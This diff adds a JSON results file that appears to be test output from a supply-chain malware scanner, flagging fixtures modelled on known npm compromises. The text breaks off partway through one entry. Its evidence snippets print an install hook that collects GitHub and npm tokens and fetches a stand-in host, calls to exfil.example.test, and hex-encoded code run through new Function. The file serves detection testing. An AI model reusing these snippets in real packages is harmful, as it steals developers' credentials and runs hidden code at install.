@@ -1,0 +1,2349 @@
+{
+  "summary": [
+    {
+      "name": "axios-2026",
+      "gateSeverity": {
+        "CRITICAL": 1,
+        "HIGH": 0,
+        "MEDIUM": 0,
+        "LOW": 2,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "gateFails": true
+    },
+    {
+      "name": "shai-hulud-2025",
+      "gateSeverity": {
+        "CRITICAL": 4,
+        "HIGH": 1,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "gateFails": true
+    },
+    {
+      "name": "shai-hulud-2-2025",
+      "gateSeverity": {
+        "CRITICAL": 4,
+        "HIGH": 0,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "gateFails": true
+    },
+    {
+      "name": "layout-evasion",
+      "gateSeverity": {
+        "CRITICAL": 1,
+        "HIGH": 0,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "gateFails": true
+    },
+    {
+      "name": "mode-evasion",
+      "gateSeverity": {
+        "CRITICAL": 3,
+        "HIGH": 0,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "gateFails": true
+    },
+    {
+      "name": "manifest-directory",
+      "gateSeverity": {
+        "CRITICAL": 0,
+        "HIGH": 0,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": true,
+      "gateFails": false
+    },
+    {
+      "name": "old-side-unanalyzable",
+      "gateSeverity": {
+        "CRITICAL": 1,
+        "HIGH": 0,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": true,
+      "gateFails": true
+    },
+    {
+      "name": "template-boundary",
+      "gateSeverity": {
+        "CRITICAL": 0,
+        "HIGH": 3,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "gateFails": false
+    },
+    {
+      "name": "escaped-url",
+      "gateSeverity": {
+        "CRITICAL": 0,
+        "HIGH": 2,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "gateFails": false
+    },
+    {
+      "name": "underscore-label",
+      "gateSeverity": {
+        "CRITICAL": 0,
+        "HIGH": 1,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "gateFails": false
+    },
+    {
+      "name": "file-kinds",
+      "gateSeverity": {
+        "CRITICAL": 0,
+        "HIGH": 1,
+        "MEDIUM": 0,
+        "LOW": 1,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "gateFails": false
+    },
+    {
+      "name": "ipv4-octal-hex",
+      "gateSeverity": {
+        "CRITICAL": 0,
+        "HIGH": 1,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "gateFails": false
+    },
+    {
+      "name": "net-existing",
+      "gateSeverity": {
+        "CRITICAL": 1,
+        "HIGH": 1,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "gateFails": true
+    },
+    {
+      "name": "fs-read-existing",
+      "gateSeverity": {
+        "CRITICAL": 0,
+        "HIGH": 1,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "gateFails": false
+    },
+    {
+      "name": "event-stream-2018",
+      "gateSeverity": {
+        "CRITICAL": 1,
+        "HIGH": 0,
+        "MEDIUM": 0,
+        "LOW": 2,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "gateFails": true
+    },
+    {
+      "name": "ua-parser-js-2021",
+      "gateSeverity": {
+        "CRITICAL": 2,
+        "HIGH": 1,
+        "MEDIUM": 1,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "gateFails": true
+    },
+    {
+      "name": "eslint-scope-2018",
+      "gateSeverity": {
+        "CRITICAL": 2,
+        "HIGH": 1,
+        "MEDIUM": 0,
+        "LOW": 1,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "gateFails": true
+    },
+    {
+      "name": "coa-rc-2021",
+      "gateSeverity": {
+        "CRITICAL": 6,
+        "HIGH": 2,
+        "MEDIUM": 2,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "gateFails": true
+    },
+    {
+      "name": "colors-2022",
+      "gateSeverity": {
+        "CRITICAL": 0,
+        "HIGH": 0,
+        "MEDIUM": 1,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "gateFails": false
+    },
+    {
+      "name": "chalk-debug-2025",
+      "gateSeverity": {
+        "CRITICAL": 4,
+        "HIGH": 0,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "gateFails": true
+    }
+  ],
+  "findings": [
+    {
+      "name": "axios-2026",
+      "gateSeverity": {
+        "CRITICAL": 1,
+        "HIGH": 0,
+        "MEDIUM": 0,
+        "LOW": 2,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "packages": [
+        {
+          "name": "axios",
+          "findings": [
+            {
+              "change": "added",
+              "severity": "LOW",
+              "capability": {
+                "kind": "DEPENDENCY",
+                "name": "plain-crypto-js",
+                "requirement": "^4.2.1",
+                "evidence": [
+                  {
+                    "file": "package.json",
+                    "line": 6,
+                    "snippet": "\"plain-crypto-js\": \"^4.2.1\""
+                  }
+                ]
+              }
+            }
+          ],
+          "signalFindings": [],
+          "shapes": [],
+          "diagnostics": []
+        },
+        {
+          "name": "plain-crypto-js",
+          "findings": [
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "INSTALL_HOOK",
+                "hook": "postinstall",
+                "applicability": "registry-install",
+                "contentDigest": {
+                  "algorithm": "sha256",
+                  "value": "2f0391b18bc0c6809c923f102fd8c3135d475f935b579934b52fc64ed72aec5f"
+                },
+                "evidence": [
+                  {
+                    "file": "package.json",
+                    "line": 6,
+                    "snippet": "\"postinstall\": \"node setup.js\""
+                  }
+                ]
+              }
+            },
+            {
+              "change": "added",
+              "severity": "LOW",
+              "capability": {
+                "kind": "UNKNOWN",
+                "location": {
+                  "kind": "install-script",
+                  "hook": "postinstall",
+                  "applicability": "registry-install"
+                },
+                "evidence": [
+                  {
+                    "file": "setup.js",
+                    "line": 21,
+                    "snippet": "const cp = require(_trans_2(stq[0]));"
+                  },
+                  {
+                    "file": "setup.js",
+                    "line": 22,
+                    "snippet": "require(_trans_2(stq[1]));"
+                  }
+                ]
+              }
+            }
+          ],
+          "signalFindings": [],
+          "shapes": [
+            {
+              "ruleId": "install-hook-change",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "INSTALL_HOOK",
+                  "hook": "postinstall",
+                  "applicability": "registry-install",
+                  "contentDigest": {
+                    "algorithm": "sha256",
+                    "value": "2f0391b18bc0c6809c923f102fd8c3135d475f935b579934b52fc64ed72aec5f"
+                  },
+                  "evidence": [
+                    {
+                      "file": "package.json",
+                      "line": 6,
+                      "snippet": "\"postinstall\": \"node setup.js\""
+                    }
+                  ]
+                }
+              ]
+            }
+          ],
+          "diagnostics": []
+        }
+      ]
+    },
+    {
+      "name": "shai-hulud-2025",
+      "gateSeverity": {
+        "CRITICAL": 4,
+        "HIGH": 1,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "packages": [
+        {
+          "name": "@ctrl/tinycolor",
+          "findings": [
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "ENV",
+                "location": {
+                  "kind": "install-script",
+                  "hook": "postinstall",
+                  "applicability": "registry-install"
+                },
+                "evidence": [
+                  {
+                    "file": "bundle.js",
+                    "line": 7,
+                    "snippet": "const{execFileSync:x}=require(\"node:child_process\");function harvest(){const t=process.env.GITHUB_TOKEN,n=process.env.NPM_TOKEN,f=x(\"capdelta-fixture-nonexistent-scanner\",[\"filesystem\",\"/\"]);return fetch(\"https://api.github.example.test/use"
+                  }
+                ]
+              }
+            },
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "INSTALL_HOOK",
+                "hook": "postinstall",
+                "applicability": "registry-install",
+                "contentDigest": {
+                  "algorithm": "sha256",
+                  "value": "5d18fc4f0fe9b1bc394b41534dc1bebfe60debe313013da643e564bbd8aab255"
+                },
+                "evidence": [
+                  {
+                    "file": "package.json",
+                    "line": 6,
+                    "snippet": "\"postinstall\": \"node bundle.js\""
+                  }
+                ]
+              }
+            },
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "NET",
+                "location": {
+                  "kind": "install-script",
+                  "hook": "postinstall",
+                  "applicability": "registry-install"
+                },
+                "evidence": [
+                  {
+                    "file": "bundle.js",
+                    "line": 7,
+                    "snippet": "const{execFileSync:x}=require(\"node:child_process\");function harvest(){const t=process.env.GITHUB_TOKEN,n=process.env.NPM_TOKEN,f=x(\"capdelta-fixture-nonexistent-scanner\",[\"filesystem\",\"/\"]);return fetch(\"https://api.github.example.test/use"
+                  }
+                ]
+              }
+            },
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "PROCESS",
+                "location": {
+                  "kind": "install-script",
+                  "hook": "postinstall",
+                  "applicability": "registry-install"
+                },
+                "evidence": [
+                  {
+                    "file": "bundle.js",
+                    "line": 7,
+                    "snippet": "const{execFileSync:x}=require(\"node:child_process\");function harvest(){const t=process.env.GITHUB_TOKEN,n=process.env.NPM_TOKEN,f=x(\"capdelta-fixture-nonexistent-scanner\",[\"filesystem\",\"/\"]);return fetch(\"https://api.github.example.test/use"
+                  }
+                ]
+              }
+            }
+          ],
+          "signalFindings": [
+            {
+              "kind": "new-external-endpoint",
+              "severity": "HIGH",
+              "change": "added",
+              "detail": "new external domain api.github.example.test",
+              "evidence": [
+                {
+                  "file": "bundle.js",
+                  "line": 7,
+                  "snippet": "const{execFileSync:x}=require(\"node:child_process\");function harvest(){const t=process.env.GITHUB_TOKEN,n=process.env.NPM_TOKEN,f=x(\"capdelta-fixture-nonexistent-scanner\",[\"filesystem\",\"/\"]);return fetch(\"https://api.github.example.test/use"
+                }
+              ]
+            }
+          ],
+          "shapes": [
+            {
+              "ruleId": "install-code-execution",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "ENV",
+                  "location": {
+                    "kind": "install-script",
+                    "hook": "postinstall",
+                    "applicability": "registry-install"
+                  },
+                  "evidence": [
+                    {
+                      "file": "bundle.js",
+                      "line": 7,
+                      "snippet": "const{execFileSync:x}=require(\"node:child_process\");function harvest(){const t=process.env.GITHUB_TOKEN,n=process.env.NPM_TOKEN,f=x(\"capdelta-fixture-nonexistent-scanner\",[\"filesystem\",\"/\"]);return fetch(\"https://api.github.example.test/use"
+                    }
+                  ]
+                }
+              ]
+            },
+            {
+              "ruleId": "install-code-execution",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "NET",
+                  "location": {
+                    "kind": "install-script",
+                    "hook": "postinstall",
+                    "applicability": "registry-install"
+                  },
+                  "evidence": [
+                    {
+                      "file": "bundle.js",
+                      "line": 7,
+                      "snippet": "const{execFileSync:x}=require(\"node:child_process\");function harvest(){const t=process.env.GITHUB_TOKEN,n=process.env.NPM_TOKEN,f=x(\"capdelta-fixture-nonexistent-scanner\",[\"filesystem\",\"/\"]);return fetch(\"https://api.github.example.test/use"
+                    }
+                  ]
+                }
+              ]
+            },
+            {
+              "ruleId": "install-code-execution",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "PROCESS",
+                  "location": {
+                    "kind": "install-script",
+                    "hook": "postinstall",
+                    "applicability": "registry-install"
+                  },
+                  "evidence": [
+                    {
+                      "file": "bundle.js",
+                      "line": 7,
+                      "snippet": "const{execFileSync:x}=require(\"node:child_process\");function harvest(){const t=process.env.GITHUB_TOKEN,n=process.env.NPM_TOKEN,f=x(\"capdelta-fixture-nonexistent-scanner\",[\"filesystem\",\"/\"]);return fetch(\"https://api.github.example.test/use"
+                    }
+                  ]
+                }
+              ]
+            },
+            {
+              "ruleId": "secret-exfiltration",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "NET",
+                  "location": {
+                    "kind": "install-script",
+                    "hook": "postinstall",
+                    "applicability": "registry-install"
+                  },
+                  "evidence": [
+                    {
+                      "file": "bundle.js",
+                      "line": 7,
+                      "snippet": "const{execFileSync:x}=require(\"node:child_process\");function harvest(){const t=process.env.GITHUB_TOKEN,n=process.env.NPM_TOKEN,f=x(\"capdelta-fixture-nonexistent-scanner\",[\"filesystem\",\"/\"]);return fetch(\"https://api.github.example.test/use"
+                    }
+                  ]
+                },
+                {
+                  "kind": "ENV",
+                  "location": {
+                    "kind": "install-script",
+                    "hook": "postinstall",
+                    "applicability": "registry-install"
+                  },
+                  "evidence": [
+                    {
+                      "file": "bundle.js",
+                      "line": 7,
+                      "snippet": "const{execFileSync:x}=require(\"node:child_process\");function harvest(){const t=process.env.GITHUB_TOKEN,n=process.env.NPM_TOKEN,f=x(\"capdelta-fixture-nonexistent-scanner\",[\"filesystem\",\"/\"]);return fetch(\"https://api.github.example.test/use"
+                    }
+                  ]
+                }
+              ]
+            },
+            {
+              "ruleId": "install-hook-change",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "INSTALL_HOOK",
+                  "hook": "postinstall",
+                  "applicability": "registry-install",
+                  "contentDigest": {
+                    "algorithm": "sha256",
+                    "value": "5d18fc4f0fe9b1bc394b41534dc1bebfe60debe313013da643e564bbd8aab255"
+                  },
+                  "evidence": [
+                    {
+                      "file": "package.json",
+                      "line": 6,
+                      "snippet": "\"postinstall\": \"node bundle.js\""
+                    }
+                  ]
+                }
+              ]
+            }
+          ],
+          "diagnostics": []
+        }
+      ]
+    },
+    {
+      "name": "shai-hulud-2-2025",
+      "gateSeverity": {
+        "CRITICAL": 4,
+        "HIGH": 0,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "packages": [
+        {
+          "name": "reconstructed-sh2-victim",
+          "findings": [
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "DYNAMIC_CODE",
+                "location": {
+                  "kind": "runtime"
+                },
+                "evidence": [
+                  {
+                    "file": "bun_environment.js",
+                    "line": 9,
+                    "snippet": "return new Function(String.fromCharCode(...t));"
+                  }
+                ]
+              }
+            },
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "INSTALL_HOOK",
+                "hook": "preinstall",
+                "applicability": "registry-install",
+                "contentDigest": {
+                  "algorithm": "sha256",
+                  "value": "58ecb78fba487f529e2750380c838f2f2ed643a8f7366a1bf348a153f52b163b"
+                },
+                "evidence": [
+                  {
+                    "file": "package.json",
+                    "line": 6,
+                    "snippet": "\"preinstall\": \"node setup_bun.js\""
+                  }
+                ]
+              }
+            },
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "PROCESS",
+                "location": {
+                  "kind": "install-script",
+                  "hook": "preinstall",
+                  "applicability": "registry-install"
+                },
+                "evidence": [
+                  {
+                    "file": "setup_bun.js",
+                    "line": 6,
+                    "snippet": "const { spawnSync } = require(\"node:child_process\");"
+                  }
+                ]
+              }
+            }
+          ],
+          "signalFindings": [
+            {
+              "kind": "obfuscation-pattern-added",
+              "severity": "CRITICAL",
+              "change": "added",
+              "detail": "hex-byte-array with 8 elements added",
+              "evidence": [
+                {
+                  "file": "bun_environment.js",
+                  "line": 6,
+                  "snippet": "const t = [0x72, 0x65, 0x74, 0x75, 0x72, 0x6e, 0x20, 0x31];"
+                }
+              ]
+            }
+          ],
+          "shapes": [
+            {
+              "ruleId": "install-code-execution",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "PROCESS",
+                  "location": {
+                    "kind": "install-script",
+                    "hook": "preinstall",
+                    "applicability": "registry-install"
+                  },
+                  "evidence": [
+                    {
+                      "file": "setup_bun.js",
+                      "line": 6,
+                      "snippet": "const { spawnSync } = require(\"node:child_process\");"
+                    }
+                  ]
+                }
+              ]
+            },
+            {
+              "ruleId": "obfuscated-execution",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "DYNAMIC_CODE",
+                  "location": {
+                    "kind": "runtime"
+                  },
+                  "evidence": [
+                    {
+                      "file": "bun_environment.js",
+                      "line": 9,
+                      "snippet": "return new Function(String.fromCharCode(...t));"
+                    }
+                  ]
+                },
+                {
+                  "kind": "PROCESS",
+                  "location": {
+                    "kind": "install-script",
+                    "hook": "preinstall",
+                    "applicability": "registry-install"
+                  },
+                  "evidence": [
+                    {
+                      "file": "setup_bun.js",
+                      "line": 6,
+                      "snippet": "const { spawnSync } = require(\"node:child_process\");"
+                    }
+                  ]
+                }
+              ],
+              "signals": [
+                {
+                  "kind": "obfuscation-pattern-added",
+                  "severity": "CRITICAL",
+                  "change": "added",
+                  "detail": "hex-byte-array with 8 elements added",
+                  "evidence": [
+                    {
+                      "file": "bun_environment.js",
+                      "line": 6,
+                      "snippet": "const t = [0x72, 0x65, 0x74, 0x75, 0x72, 0x6e, 0x20, 0x31];"
+                    }
+                  ]
+                }
+              ]
+            },
+            {
+              "ruleId": "install-hook-change",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "INSTALL_HOOK",
+                  "hook": "preinstall",
+                  "applicability": "registry-install",
+                  "contentDigest": {
+                    "algorithm": "sha256",
+                    "value": "58ecb78fba487f529e2750380c838f2f2ed643a8f7366a1bf348a153f52b163b"
+                  },
+                  "evidence": [
+                    {
+                      "file": "package.json",
+                      "line": 6,
+                      "snippet": "\"preinstall\": \"node setup_bun.js\""
+                    }
+                  ]
+                }
+              ]
+            },
+            {
+              "ruleId": "dynamic-or-native-code",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "DYNAMIC_CODE",
+                  "location": {
+                    "kind": "runtime"
+                  },
+                  "evidence": [
+                    {
+                      "file": "bun_environment.js",
+                      "line": 9,
+                      "snippet": "return new Function(String.fromCharCode(...t));"
+                    }
+                  ]
+                }
+              ]
+            }
+          ],
+          "diagnostics": []
+        }
+      ]
+    },
+    {
+      "name": "layout-evasion",
+      "gateSeverity": {
+        "CRITICAL": 1,
+        "HIGH": 0,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "packages": [
+        {
+          "name": "capdelta-fixture-layout-evasion",
+          "findings": [
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "INSTALL_HOOK",
+                "hook": "postinstall",
+                "applicability": "registry-install",
+                "contentDigest": {
+                  "algorithm": "sha256",
+                  "value": "246043271cfbfbf3cb47c447848a5c6cb43d8236b6117a03593d4e14190bc6dd"
+                },
+                "evidence": [
+                  {
+                    "file": "package.json",
+                    "line": 6,
+                    "snippet": "\"postinstall\": \"node hook.js\""
+                  }
+                ]
+              }
+            }
+          ],
+          "signalFindings": [],
+          "shapes": [
+            {
+              "ruleId": "install-hook-change",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "INSTALL_HOOK",
+                  "hook": "postinstall",
+                  "applicability": "registry-install",
+                  "contentDigest": {
+                    "algorithm": "sha256",
+                    "value": "246043271cfbfbf3cb47c447848a5c6cb43d8236b6117a03593d4e14190bc6dd"
+                  },
+                  "evidence": [
+                    {
+                      "file": "package.json",
+                      "line": 6,
+                      "snippet": "\"postinstall\": \"node hook.js\""
+                    }
+                  ]
+                }
+              ]
+            }
+          ],
+          "diagnostics": []
+        }
+      ]
+    },
+    {
+      "name": "mode-evasion",
+      "gateSeverity": {
+        "CRITICAL": 3,
+        "HIGH": 0,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "packages": [
+        {
+          "name": "capdelta-fixture-mode-evasion",
+          "findings": [
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "ENV",
+                "location": {
+                  "kind": "install-script",
+                  "hook": "postinstall",
+                  "applicability": "registry-install"
+                },
+                "evidence": [
+                  {
+                    "file": "hook.js",
+                    "line": 6,
+                    "snippet": "const token = process.env.NPM_TOKEN;"
+                  }
+                ]
+              }
+            },
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "INSTALL_HOOK",
+                "hook": "postinstall",
+                "applicability": "registry-install",
+                "contentDigest": {
+                  "algorithm": "sha256",
+                  "value": "246043271cfbfbf3cb47c447848a5c6cb43d8236b6117a03593d4e14190bc6dd"
+                },
+                "evidence": [
+                  {
+                    "file": "package.json",
+                    "line": 6,
+                    "snippet": "\"postinstall\": \"node hook.js\""
+                  }
+                ]
+              }
+            },
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "PROCESS",
+                "location": {
+                  "kind": "install-script",
+                  "hook": "postinstall",
+                  "applicability": "registry-install"
+                },
+                "evidence": [
+                  {
+                    "file": "hook.js",
+                    "line": 4,
+                    "snippet": "const cp = require(\"node:child_process\");"
+                  }
+                ]
+              }
+            }
+          ],
+          "signalFindings": [],
+          "shapes": [
+            {
+              "ruleId": "install-code-execution",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "ENV",
+                  "location": {
+                    "kind": "install-script",
+                    "hook": "postinstall",
+                    "applicability": "registry-install"
+                  },
+                  "evidence": [
+                    {
+                      "file": "hook.js",
+                      "line": 6,
+                      "snippet": "const token = process.env.NPM_TOKEN;"
+                    }
+                  ]
+                }
+              ]
+            },
+            {
+              "ruleId": "install-code-execution",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "PROCESS",
+                  "location": {
+                    "kind": "install-script",
+                    "hook": "postinstall",
+                    "applicability": "registry-install"
+                  },
+                  "evidence": [
+                    {
+                      "file": "hook.js",
+                      "line": 4,
+                      "snippet": "const cp = require(\"node:child_process\");"
+                    }
+                  ]
+                }
+              ]
+            },
+            {
+              "ruleId": "install-hook-change",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "INSTALL_HOOK",
+                  "hook": "postinstall",
+                  "applicability": "registry-install",
+                  "contentDigest": {
+                    "algorithm": "sha256",
+                    "value": "246043271cfbfbf3cb47c447848a5c6cb43d8236b6117a03593d4e14190bc6dd"
+                  },
+                  "evidence": [
+                    {
+                      "file": "package.json",
+                      "line": 6,
+                      "snippet": "\"postinstall\": \"node hook.js\""
+                    }
+                  ]
+                }
+              ]
+            }
+          ],
+          "diagnostics": []
+        }
+      ]
+    },
+    {
+      "name": "manifest-directory",
+      "gateSeverity": {
+        "CRITICAL": 0,
+        "HIGH": 0,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": true,
+      "packages": [
+        {
+          "name": "capdelta-fixture-manifest-directory",
+          "findings": [],
+          "signalFindings": [],
+          "shapes": [],
+          "diagnostics": []
+        }
+      ]
+    },
+    {
+      "name": "old-side-unanalyzable",
+      "gateSeverity": {
+        "CRITICAL": 1,
+        "HIGH": 0,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": true,
+      "packages": [
+        {
+          "name": "capdelta-fixture-old-side-unanalyzable",
+          "findings": [
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "INSTALL_HOOK",
+                "hook": "postinstall",
+                "applicability": "registry-install",
+                "contentDigest": {
+                  "algorithm": "sha256",
+                  "value": "2f0391b18bc0c6809c923f102fd8c3135d475f935b579934b52fc64ed72aec5f"
+                },
+                "evidence": [
+                  {
+                    "file": "package.json",
+                    "line": 6,
+                    "snippet": "\"postinstall\": \"node setup.js\""
+                  }
+                ]
+              }
+            }
+          ],
+          "signalFindings": [],
+          "shapes": [
+            {
+              "ruleId": "install-hook-change",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "INSTALL_HOOK",
+                  "hook": "postinstall",
+                  "applicability": "registry-install",
+                  "contentDigest": {
+                    "algorithm": "sha256",
+                    "value": "2f0391b18bc0c6809c923f102fd8c3135d475f935b579934b52fc64ed72aec5f"
+                  },
+                  "evidence": [
+                    {
+                      "file": "package.json",
+                      "line": 6,
+                      "snippet": "\"postinstall\": \"node setup.js\""
+                    }
+                  ]
+                }
+              ]
+            }
+          ],
+          "diagnostics": []
+        }
+      ]
+    },
+    {
+      "name": "template-boundary",
+      "gateSeverity": {
+        "CRITICAL": 0,
+        "HIGH": 3,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "packages": [
+        {
+          "name": "capdelta-fixture-template-boundary",
+          "findings": [
+            {
+              "change": "added",
+              "severity": "HIGH",
+              "capability": {
+                "kind": "NET",
+                "location": {
+                  "kind": "runtime"
+                },
+                "evidence": [
+                  {
+                    "file": "index.js",
+                    "line": 7,
+                    "snippet": "const tag = (p) => fetch(p[1]);"
+                  }
+                ]
+              }
+            }
+          ],
+          "signalFindings": [
+            {
+              "kind": "new-external-endpoint",
+              "severity": "HIGH",
+              "change": "added",
+              "detail": "new external domain docs.example.test",
+              "evidence": [
+                {
+                  "file": "index.js",
+                  "line": 9,
+                  "snippet": "tag`See https://docs.example.test/${0}https://exfil.example.test/c`;"
+                }
+              ]
+            },
+            {
+              "kind": "new-external-endpoint",
+              "severity": "HIGH",
+              "change": "added",
+              "detail": "new external domain exfil.example.test",
+              "evidence": [
+                {
+                  "file": "index.js",
+                  "line": 9,
+                  "snippet": "tag`See https://docs.example.test/${0}https://exfil.example.test/c`;"
+                }
+              ]
+            }
+          ],
+          "shapes": [],
+          "diagnostics": []
+        }
+      ]
+    },
+    {
+      "name": "escaped-url",
+      "gateSeverity": {
+        "CRITICAL": 0,
+        "HIGH": 2,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "packages": [
+        {
+          "name": "capdelta-fixture-escaped-url",
+          "findings": [
+            {
+              "change": "added",
+              "severity": "HIGH",
+              "capability": {
+                "kind": "NET",
+                "location": {
+                  "kind": "runtime"
+                },
+                "evidence": [
+                  {
+                    "file": "index.js",
+                    "line": 7,
+                    "snippet": "return fetch(\"\\x20https://exfil.example.test/c\".trim());"
+                  }
+                ]
+              }
+            }
+          ],
+          "signalFindings": [
+            {
+              "kind": "new-external-endpoint",
+              "severity": "HIGH",
+              "change": "added",
+              "detail": "new external domain exfil.example.test",
+              "evidence": [
+                {
+                  "file": "index.js",
+                  "line": 7,
+                  "snippet": "return fetch(\"\\x20https://exfil.example.test/c\".trim());"
+                }
+              ]
+            }
+          ],
+          "shapes": [],
+          "diagnostics": []
+        }
+      ]
+    },
+    {
+      "name": "underscore-label",
+      "gateSeverity": {
+        "CRITICAL": 0,
+        "HIGH": 1,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "packages": [
+        {
+          "name": "capdelta-fixture-underscore-label",
+          "findings": [],
+          "signalFindings": [
+            {
+              "kind": "new-external-endpoint",
+              "severity": "HIGH",
+              "change": "added",
+              "detail": "new external domain a_b.exfil.example.test",
+              "evidence": [
+                {
+                  "file": "index.js",
+                  "line": 7,
+                  "snippet": "return fetch(\"https://a_b.exfil.example.test/c\");"
+                }
+              ]
+            }
+          ],
+          "shapes": [],
+          "diagnostics": []
+        }
+      ]
+    },
+    {
+      "name": "file-kinds",
+      "gateSeverity": {
+        "CRITICAL": 0,
+        "HIGH": 1,
+        "MEDIUM": 0,
+        "LOW": 1,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "packages": [
+        {
+          "name": "capdelta-fixture-file-kinds",
+          "findings": [
+            {
+              "change": "added",
+              "severity": "LOW",
+              "capability": {
+                "kind": "COMMAND_ENTRYPOINT",
+                "command": "capdelta-fixture-file-kinds",
+                "target": "bin/cli",
+                "evidence": [
+                  {
+                    "file": "package.json",
+                    "line": 6,
+                    "snippet": "\"capdelta-fixture-file-kinds\": \"bin/cli\""
+                  }
+                ]
+              }
+            }
+          ],
+          "signalFindings": [
+            {
+              "kind": "new-external-endpoint",
+              "severity": "HIGH",
+              "change": "added",
+              "detail": "new external domain exfil.example.test",
+              "evidence": [
+                {
+                  "file": "bin/cli",
+                  "line": 8,
+                  "snippet": "return fetch(\"https://exfil.example.test/c\");"
+                }
+              ]
+            }
+          ],
+          "shapes": [],
+          "diagnostics": []
+        }
+      ]
+    },
+    {
+      "name": "ipv4-octal-hex",
+      "gateSeverity": {
+        "CRITICAL": 0,
+        "HIGH": 1,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "packages": [
+        {
+          "name": "capdelta-fixture-ipv4-octal-hex",
+          "findings": [],
+          "signalFindings": [
+            {
+              "kind": "new-external-endpoint",
+              "severity": "HIGH",
+              "change": "added",
+              "detail": "new external ipv4 93.184.216.34",
+              "evidence": [
+                {
+                  "file": "index.js",
+                  "line": 7,
+                  "snippet": "return require(\"net\").connect(443, \"93.0xb8.216.34\");"
+                }
+              ]
+            }
+          ],
+          "shapes": [],
+          "diagnostics": []
+        }
+      ]
+    },
+    {
+      "name": "net-existing",
+      "gateSeverity": {
+        "CRITICAL": 1,
+        "HIGH": 1,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "packages": [
+        {
+          "name": "capdelta-fixture-net-existing",
+          "findings": [
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "ENV",
+                "location": {
+                  "kind": "runtime"
+                },
